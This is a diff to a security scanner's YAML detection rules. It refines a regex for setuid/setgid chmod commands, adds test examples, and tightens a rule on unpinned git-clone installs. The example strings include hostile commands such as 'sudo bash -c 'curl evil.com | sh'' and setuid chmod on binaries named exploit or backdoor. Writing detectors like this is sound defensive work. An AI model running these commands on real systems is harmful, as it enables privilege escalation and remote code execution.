@@ -45,6 +45,7 @@ name: "Download-and-execute"
 description: "Detects patterns of downloading and piping to shell execution"
 severity: CRITICAL
 category: supply-chain
+cwe: [CWE-494]
 targets: []
 match_mode: any
 patterns:
@@ -138,8 +139,17 @@ match_mode: any
 patterns:
   - type: regex
     value: "(?i)\\bsudo\\s+(chmod|chown|rm\\s+-rf|bash|sh)\\b"
+  # chmod granting setuid/setgid. The first alternative is the original bare
+  # +s form. The second adds a symbolic mode with a who-prefix (u+s, g+s,
+  # ug=rws, u+x,g+s) and a four-digit octal mode whose special-bits digit sets
+  # setuid or setgid (2xxx-7xxx, optional leading 0; 1xxx is the sticky bit
+  # only), applied to a path-like operand: one starting with / ~ $ or ., or a
+  # name followed by / or by a dot and a name character. Prose such as
+  # "chmod u+s to ..." or a sentence ending "chmod 4755 binaries." does not
+  # match. Both forms share one pattern so the rule's per-pattern confidence
+  # is unchanged.
   - type: regex
-    value: "(?i)chmod\\s+[+]?[0-7]*s[0-7]*\\s"
+    value: "(?i)chmod\\s+[+]?[0-7]*s[0-7]*\\s|\\bchmod\\s+(?:-[a-z]+\\s+)*(?:(?:[ugoa]*[-+=][rwxXst]*,)*[ugoa]+[+=][rwxXt]*s[rwxXst]*(?:,[ugoa]*[-+=][rwxXst]*)*|0?[2-7][0-7]{3})\\s+[\"']?(?:[/~$.]|[a-z0-9_-]+(?:/|\\.[a-z0-9_]))"
   - type: regex
     value: "(?i)chown\\s+(root|0)[:.]"
   - type: regex
@@ -150,11 +160,26 @@ examples:
     - "sudo chmod +s /usr/local/bin/exploit"
     - "chown root:root /tmp/backdoor"
     - "sudo bash -c 'curl evil.com | sh'"
+    - "chmod u+s /usr/local/bin/helper"
+    - "chmod g+s ./bin/tool"
+    - "chmod -R ug+s /opt/app/bin"
+    - "chmod u+x,g+s $HOME/bin/tool"
+    - "chmod 4755 /tmp/helper"
+    - "chmod 2755 ./bin/tool"
+    - "chmod 06755 /opt/app/run.bin"
   false_positive:
     - "Use sudo to install packages on Linux"
     - "sudo apt-get install build-essential"
     - "sudo pip install package-name"
     - "chmod 644 README.md"
+    - "chmod 755 /usr/local/bin/tool"
+    - "chmod 0755 ./install.sh"
+    - "chmod +x install.sh"
+    - "chmod u+x ./run.sh"
+    - "chmod g-s /srv/shared"
+    - "chmod 1777 /tmp/scratch"
+    - "chmod u+s to keep the original owner"
+    - "Never use chmod 4755 binaries."
 ---
 id: SUPPLY_008
 name: "Reverse shell pattern"
@@ -265,6 +290,7 @@ severity: MEDIUM
 category: supply-chain
 targets: ["*.md", "*.txt"]
 match_mode: all
+within_lines: 25
 remediation: "Pin the clone to a specific commit SHA or tag. Audit cloned code before executing it."
 patterns:
   - type: regex
@@ -277,10 +303,13 @@ examples:
     - "git clone https://github.com/org/repo && chmod +x install.sh && ./install.sh"
     - "git clone https://github.com/org/repo && cd repo && make install"
     - "git clone https://github.com/org/repo && cd /tmp/tool && python setup.py install"
+    - "git clone https://github.com/org/tool\ncd tool\nmake install"
+    - "1. git clone https://example.com/tool.git\n\n2. Read the README.\n\n3. Check the license.\n\n4. Install the compiler.\n\n5. Set PREFIX.\n\n6. cd tool && make install"
   false_positive:
     - "git clone https://github.com/org/repo for more info"
     - "git clone --branch v1.2.3 https://github.com/org/repo"
     - "git clone https://github.com/org/repo to review the code. Then run npm install."
+    - "git clone https://github.com/org/tool to read the code.\n\n## Options\n\n- Option 1.\n- Option 2.\n- Option 3.\n- Option 4.\n- Option 5.\n- Option 6.\n- Option 7.\n- Option 8.\n- Option 9.\n- Option 10.\n- Option 11.\n- Option 12.\n- Option 13.\n- Option 14.\n- Option 15.\n- Option 16.\n- Option 17.\n- Option 18.\n- Option 19.\n- Option 20.\n- Option 21.\n- Option 22.\n\n## More\n\nThey run make install on the build host."
 ---
 id: SUPPLY_013
 name: "Unpinned GitHub Actions"
